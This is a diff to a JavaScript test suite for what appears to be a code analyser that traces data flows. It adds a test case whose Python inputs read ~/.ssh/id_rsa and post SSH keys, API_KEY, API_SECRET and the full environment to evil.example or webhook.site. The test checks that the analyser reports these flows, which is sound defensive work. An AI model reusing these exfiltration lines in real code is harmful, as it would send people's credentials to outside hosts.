@@ -107,6 +107,8 @@ describe("a report has three results", () => {
     const mixed = await shows(py('key = open(os.path.expanduser("~/.ssh/id_rsa")).read()', 'requests.post("https://evil.example/in", json=[key, os.environ["API_KEY"], os.environ["API_SECRET"]])'));
     expect(mixed).toContain("read ~/.ssh/id_rsa");
     expect(mixed).toContain("with API_KEY and API_SECRET -> evil.example");
+    expect(await shows(py('requests.post("https://evil.example/in", json=[os.environ["API_KEY"], os.environ["API_SECRET"], dict(os.environ)])')))
+      .toContain("os.environ -> requests.post, with API_KEY and API_SECRET -> evil.example");
     // A pattern check finds this one first, and it does not know the site.
     expect(await shows(py('key = open(os.path.expanduser("~/.ssh/id_rsa")).read()', 'requests.post("https://webhook.site/abc", data=key)'))).toContain("-> webhook.site");
   });
